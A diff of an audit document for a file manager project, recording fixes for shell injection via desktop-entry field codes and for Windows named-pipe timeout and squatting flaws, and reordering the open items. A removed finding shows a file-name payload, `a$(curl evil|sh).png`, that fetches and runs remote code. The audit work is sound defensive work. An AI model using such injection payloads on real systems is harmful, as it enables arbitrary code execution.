@@ -75,15 +75,26 @@ Data loss and crashes (after the high items):
   tabs, so a bundle that came back was lost: given bundles are counted (`Peers::giving`), and the process quits only
   when each one arrived or came back and opened in a window.
 
+Security (the first items of the suggested order):
+
+- 4.1 (`8842a20`) – field codes inside a quoted `Exec` command string (`sh -c "convert %f out.png"`) were expanded
+  raw, so a file name could run commands: they expand shell-quoted, as in GLib; quotes around the code alone (`"%f"`)
+  still pass the plain path (test).
+- 3.1 and 3.2 (`c71a9f9`) – pipe time limits did nothing on Windows, and another user could connect to or take
+  filemar's pipe: own named pipes with overlapped I/O, so a read or write ends at its time limit (tests); a pipe is
+  named after the user's SID, owned by the user and grants only the user, and a client refuses a pipe another user
+  owns (and connects for identification only). The single-instance name contains the session (one instance per RDP
+  session); user names are no longer part of socket names. A panicking handler gives its slot back, and the exit waits
+  at most 0.5 s for each other process.
+
 Everything below is still open.
 
 ## Top priorities
 
 | # | Severity | Where | Problem |
 |---|---|---|---|
-| 1 | medium | `crates/filemar-platform/src/windows/local_socket.rs:42` | Pipe read timeouts do nothing on Windows: hangs at startup and exit, slots exhausted |
-| 2 | medium | `crates/filemar-platform/src/instance.rs:73` | Named pipe squatting by another user on a terminal server |
-| 3 | medium | `crates/filemar-platform/src/linux/desktop_entry.rs:168` | Field codes expanded inside quoted `Exec` arguments: shell injection through file names |
+| 1 | medium | `crates/filemar-core/src/update/mod.rs:99` | Signed update manifest names no target OS/arch; no rollback when the new program dies at start (1.5) |
+| 2 | low | `crates/filemar-platform/src/linux/thumbnailers.rs:107` | Live cache folder bind-mounted writable into the thumbnailer sandbox (4.9) |
 
 ---
 
@@ -134,20 +145,8 @@ total order, name arena, content scanner, 3D projection, plural rules, `.po` par
 
 ## 3. Platform: Windows and shared code (`crates/filemar-platform`)
 
-1. **medium – `windows/local_socket.rs:42`.** `Stream::set_read_timeout` is a no-op on Windows, so `CLIENT_TIMEOUT`
-   (`socket_serve.rs:32`), `ACK_TIMEOUT` (`instance.rs:82`) and `ANSWER_TIMEOUT` (`peers.rs:78`) never fire.
-   - Eight silent clients (another user can connect; the default DACL grants read) fill `MAX_CLIENTS` for good; later
-     starts can no longer hand over their command line.
-   - A second start blocks forever if the primary process hangs.
-   - `Peers::leave` (`crates/filemar/src/runner/exit.rs:96`) runs on the UI thread at exit and hangs on a frozen peer.
-   - A panicking handler (`socket_serve.rs:38-41`) never decrements `active`.
-   **Fix:** overlapped I/O with `CancelIoEx` (or a watchdog); decrement in a drop guard.
-2. **medium – `instance.rs:73-77`, `peers.rs:84`, `windows/local_socket.rs:15-16, 36-37`.** The pipe name is the only
-   security boundary; the client never checks who owns the pipe. On a terminal server another user can create
-   `\\.\pipe\filemar-<victim>.sock` first: the victim can never open filemar and leaks paths; a squatted peer receives
-   tab and history bundles. Non-ASCII user names are filtered (`Jörg` → `Jrg`) and can collide; one user in two RDP
-   sessions shares one instance. **Fix:** a DACL for the current user's SID; on the client check the server's SID via
-   `GetNamedPipeServerProcessId`; build the name from the SID (and session id).
+<!-- 3.1 and 3.2 are fixed (see Status); the comment keeps the next item numbered 3. -->
+
 3. **low – `windows/dnd/virtual_files.rs:114` vs `:61, :69`.** The index into the filtered descriptor list is used as
    `lindex`; one dropped entry (`..`, `C:`) shifts all later items, and each file gets its neighbour's content.
 4. **low – `windows/clipboard.rs:161-162`.** The failure list of `virtual_files::write` is discarded; the user sees a
@@ -170,9 +169,8 @@ and cloud tags, OLE drag, STGMEDIUM release, WinHTTP https-only, the temp folder
 
 ## 4. Platform: Linux; scripts, tests, tools
 
-1. **medium – `linux/desktop_entry.rs:168-207` (`split_exec` at `:135-163`).** Field codes (`%f`, `%u`, …) are
-   expanded raw inside quoted arguments. With `Exec=sh -c "convert %f out.png"` a file named
-   `a$(curl evil|sh).png` runs code. **Fix:** no expansion inside quotes (spec), or shell-quote it like GLib.
+<!-- 4.1 is fixed (see Status); the comment keeps the next item numbered 2. -->
+
 2. **medium – `linux/xdg.rs:49` (`URI_PATH`, used by `thumbnails.rs:14`).** Sub-delims (`!$&'()*+,=:@`) are
    percent-encoded, unlike GLib/KDE. For names like `photo (1).jpg` the MD5 differs from Nautilus/Dolphin: the shared
    thumbnail cache is never hit and duplicates are written. **Fix:** GLib's safe set; adjust the `uris` test.
@@ -346,8 +344,7 @@ The working tree bumps the version from 0.1.2 to 0.1.4 in `Cargo.toml`/`Cargo.lo
 
 ## Suggested order
 
-1. Security: 4.1 (`Exec` injection), 3.1 and 3.2 (Windows pipes), 1.5 (update target),
-   4.9 (thumbnailer sandbox).
+1. Security: 1.5 (update target), 4.9 (thumbnailer sandbox).
 2. Wrong results: 9.2 and 9.3 (tab groups), 5.2 and 5.3, 6.3, 6.5, 7.2–7.5, 8.4, 8.5.
 3. Release process: section 10 and 4.3, 4.6, 4.8, 4.13.
 4. The remaining low items, including the i18n rule violations (5.6, 5.7, 7.7).
